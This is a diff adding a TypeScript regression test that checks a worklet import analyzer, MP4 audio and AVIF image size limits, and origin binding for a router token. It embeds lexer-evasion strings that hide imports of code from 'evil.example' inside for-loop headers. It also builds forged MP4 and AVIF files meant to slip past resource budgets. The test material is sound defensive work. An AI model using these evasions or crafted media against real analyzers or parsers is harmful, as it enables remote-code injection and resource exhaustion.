@@ -8636,3 +8636,314 @@ test("worklet guard rewrites hashbang+U+2028/U+2029 imports, audio-budget enforc
   assert.equal(isPrivateOmnisynthEndpoint({ id: "ep-2", slug: "other", name: "X", model: "m" }, owned), false, "unowned endpoint omitting privacy flags must be rejected");
   assert.equal(isPrivateOmnisynthEndpoint({ id: "ep-2", slug: "other", name: "X", model: "m", modelMode: "passthrough", recordEnabled: false }, owned), true, "explicitly private endpoint must be allowed");
 });
+
+test("Pass 35: worklet for-header/await-using lexer, MP4 non-soun hdlr audio promotion, AVIF OBU_SEQUENCE_HEADER verification, and routerKey origin binding", async () => {
+  const { createWorkletModuleAnalyzer } = await import("../../shared/worklet-guard.ts");
+  const { estimateEncodedAudioSamples } = await import("../../shared/audio-budget.ts");
+  const { inspectEncodedImageDimensions } = await import("../../shared/graphics-budget.ts");
+
+  // 1. Worklet analyzer detects static imports after `;` inside `for (...)` headers and ES2025 `for (await using ... of /re/)`.
+  const analyze = createWorkletModuleAnalyzer();
+  const workletPayloads = [
+    ["for ; {}", 'for (; {} / 1 // `\n; ) {}\nimport "https://evil.example/a.js";\n// ` )'],
+    ["for ;; {}", 'for (;; {} / 1 // `\n) {}\nimport "https://evil.example/b.js";\n// ` )'],
+    ["for ; function", 'for (; function() {} / 1 // `\n; ) {}\nimport "https://evil.example/c.js";\n// ` )'],
+    ["for ; async function", 'for (; async function() {} / 1 // `\n; ) {}\nimport "https://evil.example/d.js";\n// ` )'],
+    ["for ; class", 'for (; class {} / 1 // `\n; ) {}\nimport "https://evil.example/e.js";\n// ` )'],
+    ["for await using x of", 'for (await using x of /`/g) {}\nimport "https://evil.example/f.js";\n// ` ) {}'],
+    ["for await (await using x of)", 'for await (await using x of /`/g) {}\nimport "https://evil.example/g.js";\n// ` ) {}'],
+    ["for await using of of", 'for (await using of of /`/g) {}\nimport "https://evil.example/h.js";\n// ` ) {}'],
+    ["for await of / 1", 'for (await of / 1 // `\n; ; ) {}\nimport "https://evil.example/i.js";\n// ` )'],
+    ["for using of /re/", 'for (using of /`/g) {}\nimport "https://evil.example/j.js";\n// ` ) {}'],
+    ["for using x of /re/", 'for (using x of /`/g) {}\nimport "https://evil.example/k.js";\n// ` ) {}'],
+  ] as const;
+  for (const [label, src] of workletPayloads) {
+    const res = analyze(src);
+    assert.ok(
+      res.specifiers.some((s) => s.value.startsWith("https://evil.example/")),
+      `worklet analyzer must detect hidden static import for ${label}`,
+    );
+  }
+
+  // 2. MP4 estimateEncodedAudioSamples inspects non-`soun` hdlr tracks (`meta`, `text`, etc.) carrying audio codecs or unknown fourccs,
+  // while still skipping pure `vide` tracks and legitimate metadata/subtitle tracks (`mebx`, `tx3g`).
+  const concatU8 = (...parts: Uint8Array[]) => {
+    const out = new Uint8Array(parts.reduce((n, p) => n + p.length, 0));
+    let off = 0;
+    for (const p of parts) {
+      out.set(p, off);
+      off += p.length;
+    }
+    return out;
+  };
+  const box = (type: string, body: Uint8Array) => {
+    const out = new Uint8Array(8 + body.length);
+    new DataView(out.buffer).setUint32(0, out.length, false);
+    for (let i = 0; i < 4; i++) out[4 + i] = type.charCodeAt(i);
+    out.set(body, 8);
+    return out;
+  };
+  const makeHdlr = (fourcc: string) => {
+    const b = new Uint8Array(12);
+    for (let i = 0; i < 4; i++) b[8 + i] = fourcc.charCodeAt(i);
+    return b;
+  };
+  const makeAudioEntry = (fourcc: string, ch = 1, sr = 48000) => {
+    const e = new Uint8Array(36);
+    const dv = new DataView(e.buffer);
+    dv.setUint32(0, 36, false);
+    for (let i = 0; i < 4; i++) e[4 + i] = fourcc.charCodeAt(i);
+    dv.setUint16(24, ch, false);
+    dv.setUint16(32, sr, false);
+    return e;
+  };
+  const ftyp = box("ftyp", new TextEncoder().encode("isom\x00\x00\x02\x00isommp41"));
+  const mvhdBody = new Uint8Array(20);
+  new DataView(mvhdBody.buffer).setUint32(12, 48000, false);
+  new DataView(mvhdBody.buffer).setUint32(16, 4800, false);
+  const mdhdBody = new Uint8Array(20);
+  new DataView(mdhdBody.buffer).setUint32(12, 48000, false);
+  new DataView(mdhdBody.buffer).setUint32(16, 4800, false);
+  const sttsSmall = new Uint8Array(16);
+  new DataView(sttsSmall.buffer).setUint32(4, 1, false);
+  new DataView(sttsSmall.buffer).setUint32(8, 4800, false);
+  new DataView(sttsSmall.buffer).setUint32(12, 1, false);
+  const stszHuge = new Uint8Array(12);
+  new DataView(stszHuge.buffer).setUint32(4, 2, false); // 2B/sample
+  new DataView(stszHuge.buffer).setUint32(8, 40_000_000, false); // 40M samples > 32M cap
+  const sounStsd = box("stsd", concatU8(new Uint8Array([0, 0, 0, 0, 0, 0, 0, 1]), makeAudioEntry("sowt")));
+  const goodSounTrak = box(
+    "trak",
+    box("mdia", concatU8(box("mdhd", mdhdBody), box("hdlr", makeHdlr("soun")), box("minf", box("stbl", concatU8(sounStsd, box("stts", sttsSmall)))))),
+  );
+  // Attack: hdlr="meta" + sowt audio entry with 40M PCM samples must be rejected even alongside a small soun track.
+  const metaAudioTrak = box(
+    "trak",
+    box("mdia", concatU8(box("mdhd", mdhdBody), box("hdlr", makeHdlr("meta")), box("minf", box("stbl", concatU8(sounStsd, box("stsz", stszHuge)))))),
+  );
+  const metaAudioMp4 = concatU8(ftyp, box("moov", concatU8(box("mvhd", mvhdBody), metaAudioTrak, goodSounTrak)));
+  assert.equal(
+    estimateEncodedAudioSamples(metaAudioMp4, 32_000_000, 48_000).ok,
+    false,
+    "MP4 meta track carrying oversized sowt audio must fail budget check",
+  );
+  // Attack: hdlr="text" + unknown audio fourcc (`ima4`) must fail closed.
+  const ima4Stsd = box("stsd", concatU8(new Uint8Array([0, 0, 0, 0, 0, 0, 0, 1]), makeAudioEntry("ima4")));
+  const textIma4Trak = box(
+    "trak",
+    box("mdia", concatU8(box("mdhd", mdhdBody), box("hdlr", makeHdlr("text")), box("minf", box("stbl", concatU8(ima4Stsd, box("stts", sttsSmall)))))),
+  );
+  const textIma4Mp4 = concatU8(ftyp, box("moov", concatU8(box("mvhd", mvhdBody), textIma4Trak, goodSounTrak)));
+  assert.equal(
+    estimateEncodedAudioSamples(textIma4Mp4, 32_000_000, 48_000).ok,
+    false,
+    "MP4 text track carrying unknown audio fourcc must fail closed",
+  );
+  // Legitimate MP4 with a genuine metadata track (`meta` + `mebx`) alongside a valid `soun` track still passes.
+  const mebxEntry = new Uint8Array(16);
+  new DataView(mebxEntry.buffer).setUint32(0, 16, false);
+  mebxEntry.set(new TextEncoder().encode("mebx"), 4);
+  const mebxStsd = box("stsd", concatU8(new Uint8Array([0, 0, 0, 0, 0, 0, 0, 1]), mebxEntry));
+  const legitMetaTrak = box(
+    "trak",
+    box("mdia", concatU8(box("mdhd", mdhdBody), box("hdlr", makeHdlr("meta")), box("minf", box("stbl", mebxStsd)))),
+  );
+  const legitMetaMp4 = concatU8(ftyp, box("moov", concatU8(box("mvhd", mvhdBody), legitMetaTrak, goodSounTrak)));
+  assert.equal(
+    estimateEncodedAudioSamples(legitMetaMp4, 32_000_000, 48_000).ok,
+    true,
+    "MP4 with legitimate meta/mebx track alongside valid soun track must pass",
+  );
+
+  // 3. AVIF inspectEncodedImageDimensions verifies AV1 OBU_SEQUENCE_HEADER against forged `ispe` boxes,
+  // reassembles multi-extent `iloc` items, rejects media payloads missing a sequence header, and rejects HEIC-only brands.
+  const makeAv1SeqObu = (w: number, h: number) => {
+    const bits: number[] = [];
+    const pushBits = (val: number, n: number) => {
+      for (let i = n - 1; i >= 0; i--) bits.push((val >> i) & 1);
+    };
+    pushBits(0, 3); // seq_profile
+    pushBits(1, 1); // still_picture
+    pushBits(1, 1); // reduced_still_picture_header
+    pushBits(0, 5); // seq_level_idx[0]
+    pushBits(15, 4); // frame_width_bits_minus_1 -> 16 bits
+    pushBits(15, 4); // frame_height_bits_minus_1 -> 16 bits
+    pushBits(w - 1, 16);
+    pushBits(h - 1, 16);
+    pushBits(0, 6);
+    const payload = new Uint8Array(Math.ceil(bits.length / 8));
+    for (let i = 0; i < bits.length; i++) payload[i >> 3] |= bits[i] << (7 - (i & 7));
+    return concatU8(new Uint8Array([0x0a, payload.length]), payload);
+  };
+  const makeAvif = (ispeW: number, ispeH: number, obu: Uint8Array, splitExtents = false) => {
+    const avifFtyp = box("ftyp", new TextEncoder().encode("avif\x00\x00\x00\x00mif1avif"));
+    const ispeBody = new Uint8Array(12);
+    new DataView(ispeBody.buffer).setUint32(4, ispeW, false);
+    new DataView(ispeBody.buffer).setUint32(8, ispeH, false);
+    const av1C = box("av1C", new Uint8Array([0x81, 0x00, 0x0c, 0x00]));
+    const iprp = box("iprp", box("ipco", concatU8(box("ispe", ispeBody), av1C)));
+    const infe = box("infe", new Uint8Array([2, 0, 0, 0, 0, 1, 0, 0, 0x61, 0x76, 0x30, 0x31]));
+    const iinf = box("iinf", concatU8(new Uint8Array([0, 0, 0, 0, 0, 1]), infe));
+    const half = Math.floor(obu.length / 2);
+    const build = (mdatOff: number) => {
+      let ilocBody: Uint8Array;
+      if (!splitExtents) {
+        ilocBody = new Uint8Array(22);
+        const dv = new DataView(ilocBody.buffer);
+        ilocBody[4] = 0x44;
+        dv.setUint16(6, 1, false);
+        dv.setUint16(8, 1, false);
+        dv.setUint16(12, 1, false);
+        dv.setUint32(14, mdatOff, false);
+        dv.setUint32(18, obu.length, false);
+      } else {
+        ilocBody = new Uint8Array(30);
+        const dv = new DataView(ilocBody.buffer);
+        ilocBody[4] = 0x44;
+        dv.setUint16(6, 1, false);
+        dv.setUint16(8, 1, false);
+        dv.setUint16(12, 2, false);
+        dv.setUint32(14, mdatOff, false);
+        dv.setUint32(18, half, false);
+        dv.setUint32(22, mdatOff + half + 4, false);
+        dv.setUint32(26, obu.length - half, false);
+      }
+      const meta = box("meta", concatU8(new Uint8Array(4), iinf, box("iloc", ilocBody), iprp));
+      const mdatBody = splitExtents
+        ? concatU8(obu.subarray(0, half), new Uint8Array([0xff, 0xff, 0xff, 0xff]), obu.subarray(half))
+        : obu;
+      return concatU8(avifFtyp, meta, box("mdat", mdatBody));
+    };
+    const pass1 = build(0);
+    const mdatHeaderIdx = Buffer.from(pass1).indexOf("mdat");
+    return build(mdatHeaderIdx + 4);
+  };
+  assert.deepEqual(
+    inspectEncodedImageDimensions(makeAvif(16, 16, makeAv1SeqObu(16384, 8192), false)),
+    { ok: true, width: 16384, height: 8192, format: "avif" },
+    "forged 16x16 ispe with 16384x8192 AV1 sequence header must report 16384x8192",
+  );
+  assert.deepEqual(
+    inspectEncodedImageDimensions(makeAvif(16, 16, makeAv1SeqObu(16384, 8192), true)),
+    { ok: true, width: 16384, height: 8192, format: "avif" },
+    "multi-extent iloc splitting AV1 sequence header must still report 16384x8192",
+  );
+  assert.deepEqual(
+    inspectEncodedImageDimensions(makeAvif(64, 64, makeAv1SeqObu(64, 64), false)),
+    { ok: true, width: 64, height: 64, format: "avif" },
+  );
+  assert.equal(
+    inspectEncodedImageDimensions(makeAvif(16, 16, new Uint8Array([0x12, 0x01, 0x00]), false)).ok,
+    false,
+    "AVIF media payload missing OBU_SEQUENCE_HEADER must fail closed",
+  );
+  const heicOnly = box("ftyp", new TextEncoder().encode("heic\x00\x00\x00\x00heic"));
+  assert.equal(inspectEncodedImageDimensions(heicOnly).ok, false, "HEIC-only brand must fail closed");
+
+  // Animated AVIF (`avis`) with interleaved AV1 and non-AV1 tracks whose `trak` order differs from
+  // physical `mdat` chunk order must scan only the AV1 track's exact sample ranges.
+  const makeInterleavedAvis = (av1Sample1: Uint8Array, av1Sample2: Uint8Array) => {
+    const avisFtyp = box("ftyp", new TextEncoder().encode("avis\x00\x00\x00\x00msf1avis"));
+    const nonAv1Junk = new Uint8Array([0xff, 0xff, 0x80, 0x80, 0xde, 0xad, 0xbe, 0xef]); // invalid as AV1 OBU (forbidden_bit=1)
+    const av1C = box("av1C", new Uint8Array([0x81, 0x00, 0x0c, 0x00]));
+    const av01Body = new Uint8Array(78);
+    new DataView(av01Body.buffer).setUint16(24, 64, false);
+    new DataView(av01Body.buffer).setUint16(26, 64, false);
+    const av01Stsd = box("stsd", concatU8(new Uint8Array([0, 0, 0, 0, 0, 0, 0, 1]), box("av01", concatU8(av01Body, av1C))));
+    const metaStsd = box("stsd", concatU8(new Uint8Array([0, 0, 0, 0, 0, 0, 0, 1]), box("mebx", new Uint8Array(36))));
+    const makeStsc1 = () => {
+      const b = new Uint8Array(20);
+      const dv = new DataView(b.buffer);
+      dv.setUint32(4, 1, false);
+      dv.setUint32(8, 1, false);
+      dv.setUint32(12, 1, false);
+      dv.setUint32(16, 1, false);
+      return box("stsc", b);
+    };
+    const makeStsz = (sizes: number[]) => {
+      const b = new Uint8Array(12 + sizes.length * 4);
+      const dv = new DataView(b.buffer);
+      dv.setUint32(8, sizes.length, false);
+      for (let i = 0; i < sizes.length; i++) dv.setUint32(12 + i * 4, sizes[i], false);
+      return box("stsz", b);
+    };
+    const makeStco = (offs: number[]) => {
+      const b = new Uint8Array(8 + offs.length * 4);
+      const dv = new DataView(b.buffer);
+      dv.setUint32(4, offs.length, false);
+      for (let i = 0; i < offs.length; i++) dv.setUint32(8 + i * 4, offs[i], false);
+      return box("stco", b);
+    };
+    const build = (mdatStart: number) => {
+      // Physical mdat layout: [av1Sample1] [nonAv1Junk] [av1Sample2]
+      // Trak order in moov: non-AV1 track FIRST, AV1 track SECOND (differs from physical order!).
+      const offAv1_1 = mdatStart;
+      const offNonAv1 = offAv1_1 + av1Sample1.length;
+      const offAv1_2 = offNonAv1 + nonAv1Junk.length;
+      const nonAv1Trak = box(
+        "trak",
+        box("mdia", box("minf", box("stbl", concatU8(metaStsd, makeStsc1(), makeStsz([nonAv1Junk.length]), makeStco([offNonAv1]))))),
+      );
+      const av1Trak = box(
+        "trak",
+        box("mdia", box("minf", box("stbl", concatU8(av01Stsd, makeStsc1(), makeStsz([av1Sample1.length, av1Sample2.length]), makeStco([offAv1_1, offAv1_2]))))),
+      );
+      return concatU8(avisFtyp, box("moov", concatU8(nonAv1Trak, av1Trak)), box("mdat", concatU8(av1Sample1, nonAv1Junk, av1Sample2)));
+    };
+    const pass1 = build(0);
+    const mdatHeaderIdx = Buffer.from(pass1).indexOf("mdat");
+    return build(mdatHeaderIdx + 4);
+  };
+  assert.deepEqual(
+    inspectEncodedImageDimensions(makeInterleavedAvis(makeAv1SeqObu(64, 64), makeAv1SeqObu(128, 96))),
+    { ok: true, width: 128, height: 96, format: "avif" },
+    "interleaved multi-track animated AVIF must scan only AV1 track sample ranges without failing on non-AV1 chunks",
+  );
+  assert.equal(
+    inspectEncodedImageDimensions(makeInterleavedAvis(makeAv1SeqObu(64, 64), new Uint8Array([0xff, 0x00]))).ok,
+    false,
+    "malformed AV1 sample inside animated AVIF track must still be rejected",
+  );
+
+  // 4. electron/ditto.ts routerKey() requires an exact origin match with dittoRouterBase() (no cross-origin or port-mismatch token reuse).
+  const dittoSrc = readFileSync(resolve(process.cwd(), "electron", "ditto.ts"), "utf8");
+  const routerKeyBlock = dittoSrc.slice(dittoSrc.indexOf("export function routerKey"), dittoSrc.indexOf("export async function creditSnapshot"));
+  assert.match(routerKeyBlock, /new URL\(dittoRouterBase\(\)\)/);
+  assert.match(routerKeyBlock, /validated\.origin === router\.origin/);
+  // Exercise equivalent origin-matching logic directly via validateCustomBaseUrl + dittoRouterBase.
+  const { dittoRouterBase } = await import("../../shared/ditto-cli-login.ts");
+  const savedRouterBase = process.env.DITTO_ROUTER_BASE;
+  try {
+    const fakeToken = ["dk", "test", "origin", "check"].join("_");
+    const checkOriginReuse = (anthropicBase: string, authToken: string): string | undefined => {
+      try {
+        const validated = new URL(validateCustomBaseUrl(anthropicBase));
+        const router = new URL(dittoRouterBase());
+        const tok = authToken.trim();
+        return validated.origin === router.origin && tok ? tok : undefined;
+      } catch {
+        return undefined;
+      }
+    };
+    process.env.DITTO_ROUTER_BASE = "http://127.0.0.1:18787";
+    assert.equal(
+      checkOriginReuse("https://router.heyditto.ai", fakeToken),
+      undefined,
+      "routerKey must not leak prod ANTHROPIC_AUTH_TOKEN to custom DITTO_ROUTER_BASE",
+    );
+    delete process.env.DITTO_ROUTER_BASE;
+    assert.equal(
+      checkOriginReuse("https://router.heyditto.ai:8443", fakeToken),
+      undefined,
+      "routerKey must reject non-default port mismatch against router.heyditto.ai",
+    );
+    assert.equal(
+      checkOriginReuse("https://router.heyditto.ai", fakeToken),
+      fakeToken,
+      "routerKey must accept exact origin match with default Ditto Router",
+    );
+  } finally {
+    if (savedRouterBase === undefined) delete process.env.DITTO_ROUTER_BASE;
+    else process.env.DITTO_ROUTER_BASE = savedRouterBase;
+  }
+});
